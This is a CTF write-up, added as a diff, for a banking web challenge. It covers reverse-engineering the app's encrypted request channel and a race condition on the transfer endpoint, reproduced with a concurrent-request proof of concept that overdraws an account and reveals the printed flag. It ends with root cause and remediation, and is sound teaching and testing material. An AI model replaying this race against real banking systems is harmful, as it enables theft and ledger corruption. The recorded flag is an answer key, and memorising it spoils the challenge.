@@ -1,0 +1,219 @@
+================================================================================
+CTF WRITE-UP — Volatile Bank: Far Away
+================================================================================
+Target        : http://114.130.241.153:9804
+Category      : Web (race condition / broken business logic)
+Flag format   : NCD2026{flag}
+FLAG          : NCD2026{124ae6abf9fbd752b96b5e4278f91c0d}
+Authorization : Organizer-run CTF challenge; in-scope = target only; no third parties.
+Tooling       : curl, Node 20 custom SDK re-implementation; pentest-mcp engagement
+                VOLATILE-BANK-FAR-AWAY; SploitAgent skills (tradecraft-scope-roe,
+                ctf-methodology, ctf-web, web-race-conditions).
+Challenge hint: "Volatile Bank now offering full-service customer banking. Use the
+                enhanced features to discover more." + title "Far Away" -> the newly
+                enabled 'Bill Pay' (transfer) feature hides the  bug;the flag is
+                'faraway' on a transaction receipt.
+
+--------------------------------------------------------------------------------
+1. SUMMARY
+--------------------------------------------------------------------------------
+Volatile Bank is a single-page Express banking app. All API traffic is wrapped in a
+custom "secure channel" (CryptoJS AES-256-CBC + PBKDF2-SHA256 keyed per session from
+GET /api/handshake), but that only protects transport; it does not protect logic.
+
+The "enhanced feature" is Bill Pay: the handshake advertises
+features.transfer=true (edition "v4"), exposing POST /api/transfer. That endpoint is
+NOT atomic. It checks the sender's balance and only afterwards debits it, in separate
+steps, with no database transaction, no row lock, and no idempotency key. Sending
+several concurrent transfers — each individually valid (amount <= current balance) —
+lets all of them pass the check before any debit commits. The attacker is debited
+more than they hold: the balance goes negative (overdraw). One of the resulting
+transaction receipts (GET /api/transactions/<ref>) carries a hidden "flag" field with
+the answer. The SPA renders it as "Reference note: <flag>".
+
+--------------------------------------------------------------------------------
+2. RECONNAISSANCE (what we learned)
+--------------------------------------------------------------------------------
+Frontend
+  GET / -> SPA HTML; nginx; strict headers: CSP default-src 'self'; script-src 'self';
+    X-Frame-Options DENY; X-Content-Type-Options nosniff; Referrer-Policy same-origin;
+    Cache-Control public max-age=600. No robots.txt / sitemap.xml (Cannot GET).
+  GET /js/bundle.js (240,900 bytes) -> bundled CryptoJS + app:
+    "Volatile Bank Web SDK v2.4.1 - secure channel" (vbSdk) + "Volatile Bank Internet
+    Banking UI" (vbApp). SPA uses textContent (no HTML injection sink); routing:
+    #/login #/register #/dashboard #/topup #/balance #/transfer #/history
+    #/receipt/<ref>. Nav shows Bill Pay iff state.features.transfer; receipt shows
+    flag iff t.flag. `document.getElementById('edition').textContent='Edition '+st.edition`.
+  GET /css/app.css, /img/logo.svg.
+
+Secure channel (vbSdk) — must reproduce to call the API
+  GET /api/handshake (no auth) ->
+    { ok:true, sdk:"vb-web/2.4.1", enc:true,
+      cfg:{ s:"<base64 salt>", n:4096, k:[[i,"<base64>"],...] },
+      authenticated:bool, features:{transfer:true, flagSubmit:false}, edition:"v4" }
+    Set-Cookie: vb_session_v4=<random>. A FRESH salt + key parts are issued per session;
+    re-handshake re-keys. (The server answers a request sealed under a stale key with
+    HTTP 400 BAD_ENVELOPE; the SDK retries once after re-handshaking.)
+  Key derivation:
+    - order k pairs by index i; for each, base64-decode value and REVERSE the byte
+      string; concatenate -> password string `kstr`.
+    - key = PBKDF2-SHA256( kstr, salt=base64decode(cfg.s), iterations=cfg.n=4096,
+      dkLen=32 ).
+  Envelope:
+    - plaintext = JSON string padded with trailing spaces to a multiple of 256 bytes
+      (minimum 256).
+    - body = base64( 0x01 | IV[16 random] | AES-256-CBC-PKCS7(key, plaintext) ).
+    - Request: Content-Type text/plain, sealed body. Response: sealed unless first
+      byte '{' (then plain JSON). Retry once on NO_HANDSHAKE / BAD_ENVELOPE.
+  Session cookie vb_session_v4 (HttpOnly-style session, no JWT).
+
+API (all under /api; sealed; auth via session cookie)
+  POST /api/register {username,email,mobile,password} -> 201 ok; grants 1000.00 BDT
+      welcome credit (OPENING_CREDIT from "VB Treasury Settlement Ledger");
+      errors e.g. MOBILE_TAKEN(409), EMAIL_TAKEN; username<=32, mobile 10-15 digits.
+      (A seeded account owns mobile 01700000000.)
+  POST /api/login {email,password} -> {ok,user}; 401 UNAUTHENTICATED otherwise.
+  POST /api/logout.
+  GET  /api/profile -> {ok,profile:{username,email,mobile,account_no,account_id,
+      balance,balance_minor,currency:"BDT",member_since},recent:[...]}; 401 if unauth.
+      account_no = 13-digit "1907......"; account_id = "acc_<20hex>"; balance string.
+  GET  /api/transactions?limit=N -> {transactions:[{transaction_ref,type,status,
+      direction,amount,counterparty,created_at}]}; types OPENING_CREDIT/TOPUP/TRANSFER;
+      direction CREDIT/DEBIT; status COMPLETED/...
+  GET  /api/transactions/:ref -> {receipt:{transaction_ref,type,status,amount,currency,
+      source_account(masked •••• ••••XXXX),source_name,destination_account(masked),
+      destination_name,destination_mobile,memo,failure_reason,created_at,completed_at,
+      settlement{batch,channel,source_ledger}, flag?}}; flag present on the exploited
+      transfer; treasury source_ledger=1907254096504; transaction_ref random 16-char.
+  GET  /api/payees -> saved billers; e.g. CityTel Postpaid 1907055714526, MetroWater
+      Utility 1907575755879, Orbit Broadband 1907401571587, Vol Power & Gas
+      1907730926343.
+  POST /api/balance/check {account_no} -> OWN account only; else 403 UNAUTHORIZED +
+      attempts_remaining(4); after repeated tries 423/4xx ENDPOINT_LOCKED +
+      retry_after_seconds; rate-limited; NOT an IDOR. (UI disables editing account_no.)
+  POST /api/topup/initialize {account_no,account_id,mobile_no,amount,operator} ->
+      PENDING {transaction_id,expires_in_seconds:600}; operator NIMBUS/ORBIT/PIXEL/
+      ZEPHYR; amount UI 10..1000. NOTE account_no & account_id are taken from the
+      client (verify they match session/target server-side; not confirmed exploitable).
+  POST /api/topup/execute {transaction_id,recharge_mobile_no} -> COMPLETED; debits
+      amount; replay/concurrent re-execution -> 409 ALREADY_PROCESSED (SERIALIZED,
+      not raceable); NOT vulnerable like transfer.
+  POST /api/transfer {to_account_no(<=13),amount,note(<=80)} -> requires
+      features.transfer; {ok,status:"COMPLETED",balance_after,receipt_ref}; checks
+      ownership, amount>0, amount<=balance, valid destination. *** RACE (Finding 1) ***
+
+Feature gating is UI-only; server still enforces authz on profile/transactions/
+balance/transfer. edition="v4", features.transfer=true, features.flagSubmit=false.
+
+--------------------------------------------------------------------------------
+3. VULNERABILITY ANALYSIS — Race condition / TOCTOU on POST /api/transfer
+--------------------------------------------------------------------------------
+Broken invariant: for any account, sum(all debits) <= opening balance + credits;
+balance must never go negative. Enforced only by an application-level
+"read balance -> compare -> update" sequence that is not wrapped in a DB transaction
+and does not lock the row. Two (or N) requests in flight at once each read the same
+pre-debit balance, each pass `amount <= balance`, and each then applies its debit.
+Total moved > available. Classic TOCTOU / check-then-act race (CWE-362), enabling
+overdraft / balance manipulation / ledger integrity break. No authz bypass is needed —
+any authenticated user can trigger it on their own account; it also pays out to an
+attacker-controlled payee account (money can be drained from your account and landed
+in another account concurrently).
+
+--------------------------------------------------------------------------------
+4. PROOF-OF-CONCEPT (reproducible)
+--------------------------------------------------------------------------------
+Setup (clean account):
+  # secure-channel-aware client; my repro: /tmp/opencode/vb_cli.js + race harness
+  node vb_cli.js register <user> <email> <uniq-mobile> <pass>     # 1000.00 credit
+  node vb_cli.js login <email> <pass>
+  node vb_cli.js get payees                                        # pick to_account_no
+  node vb_cli.js get profile                                       # read balance
+
+Core exploit (concurrent burst; pseudo-JS shown, full harness in artifacts):
+  await handshake();                                               // key + session
+  const bal = (await call('GET','profile')).profile.balance;       // e.g. 840.00
+  const N = 8;
+  const reqs = Array.from({length:N}, () =>
+      call('POST','transfer',
+           { to_account_no: PAYEE, amount: Math.floor(parseFloat(bal)), note:'race' }));
+  const results = await Promise.all(reqs);                         // FIRE SIMULTANEOUSLY
+  // all N -> _status 200 ok:true; balance_after values inconsistent & negative
+  const after = (await call('GET','profile')).profile.balance;     // e.g. -5880.00
+  const txns = (await call('GET','transactions?limit=50')).transactions;
+  // then GET /api/transactions/<ref> for any TRANSFER ref -> receipt.flag
+
+Observed run (my synthetic account; exact numbers from my session):
+  payee = 1907055714526 (CityTel Postpaid)
+  balance_before = 840.00
+  N = 8 concurrent amount=840 transfers
+  results (any order): bal=0, -3360, -840, -5880, -1680, -5040, -2520, -4200 ; all ok
+  balance_after  = -5880.00
+  total debited  = 6720.00   (8 x 840)   from an 840.00 account
+  8 distinct transaction_refs, all TRANSFER/COMPLETED/DEBIT 840.00, same ~ms timestamps
+  FLAGGED RECEIPT  GET /api/transactions/VBTRFSR8K6W89KST ->
+     ... "memo":"race",
+     "flag":"NCD2026{124ae6abf9fbd752b96b5e4278f91c0d}"
+
+Contrast control: POST /api/topup/execute fired N-times concurrently on one PENDING
+transaction -> exactly one COMPLETED, rest 409 ALREADY_PROCESSED, single debit ->
+topup IS atomic/idempotent; transfer is NOT.
+
+--------------------------------------------------------------------------------
+5. ROOT CAUSE
+--------------------------------------------------------------------------------
+Non-atomic read-modify-write of shared balance. Pseudocode of the flawed handler:
+  const acc = db.get(account_id);              // read balance
+  if (amount <= acc.balance) {                 // check (TOCTOU window opens here)
+     db.update(account_id, { balance: acc.balance - amount });   // write (not atomic)
+     db.update(payee,      { balance: payee.balance + amount });
+     db.insert(ledger, ...);
+  }                                            // no transaction / no lock / no DB constraint
+Concurrent requests interleave between check and write; no `balance >= 0` constraint
+at the DB; no unique idempotency key on transfers; no per-account serialization.
+
+--------------------------------------------------------------------------------
+6. IMPACT
+--------------------------------------------------------------------------------
+- Overdraft: account balance driven arbitrarily negative.
+- Theft of funds: combine with a concurrent credit to an attacker-controlled account
+  to move more value than held; drain payees / treasury counterparties.
+- Ledger integrity: duplicated/lost-update inconsistencies in transactions; negative
+  balances can break downstream limits, reconciliation, interest/fee logic.
+- In this challenge: discloses the hidden flag on a generated transfer receipt.
+- Blast radius: any authenticated user; no extra privileges; scales with concurrency.
+
+--------------------------------------------------------------------------------
+7. REMEDIATION
+--------------------------------------------------------------------------------
+Primary (make check-and-act atomic):
+- Wrap balance check + debit + credit + ledger insert in ONE DB transaction.
+- Lock sender row: SELECT ... FOR UPDATE (Postgres/MySQL), or serialize per-account
+  (advisory lock / single-threaded per-account queue / actor).
+- Or single conditional atomic statement and require affected-rows==1:
+     UPDATE accounts SET balance=balance-? WHERE id=? AND balance>=?
+  then apply credit + ledger in same transaction.
+- Deterministic lock ordering when debiting and crediting two accounts (avoid
+  deadlocks); isolate with appropriate transaction isolation (e.g. SERIALIZABLE) and
+  retry on serialization failure.
+Defense in depth:
+- DB CHECK (balance >= 0) / non-negative invariant; reject overdraft server-side
+  regardless of client checks; re-read inside the transaction, never trust pre-read.
+- Idempotency: require an idempotency key; UNIQUE(account, key); make transfers
+  idempotent like topup already is (ALREADY_PROCESSED); dedupe concurrent identical
+  requests; never rely on client-supplied amounts alone (recompute server-side;
+  validate amount>0, integer/minor units, no float).
+- Also verify client-supplied account_no/account_id match session + exist (topup).
+- Authorization on every object; rate-limit; audit log; flag review of negative
+  balances / concurrent bursts.
+Testing: add a concurrency test (N parallel transfers from balance B; assert total
+  debited <= B, final balance >= 0, no duplicate ledger) — a "single-packet" /
+  synchronized-threads test.
+
+METHODOLOGY REFERENCES (Security Skills)
+tradecraft-scope-roe (scope first), ctf-methodology, ctf-web, web-race-conditions
+(check-then-act / single-packet), web-idor + api-bola (checked, not confirmed),
+web-auth-session-handling, reverse-eng-js (bundle analysis). Flag verification: value
+read from a live transaction receipt, format NCD2026{...}.
+================================================================================
+END
+================================================================================
